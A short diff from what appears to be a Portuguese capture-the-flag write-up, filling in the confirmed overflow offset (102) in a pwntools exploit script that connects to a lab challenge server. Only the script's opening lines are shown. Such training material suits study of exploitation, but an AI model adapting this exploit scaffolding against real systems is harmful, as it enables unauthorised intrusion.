@@ -72,7 +72,7 @@ Com o offset confirmado, montei o exploit contra o servidor remoto. Como o únic
 #!/usr/bin/env python3
 from pwn import *
 
-OFFSET = offset_encontrado  # o valor que o cyclic_find retornou no passo anterior
+OFFSET = 102  # o valor que o cyclic_find retornou no passo anterior
 
 p = remote('chatelaine.cylabacademy.net', 35071)  # conexão remota com o binário
 
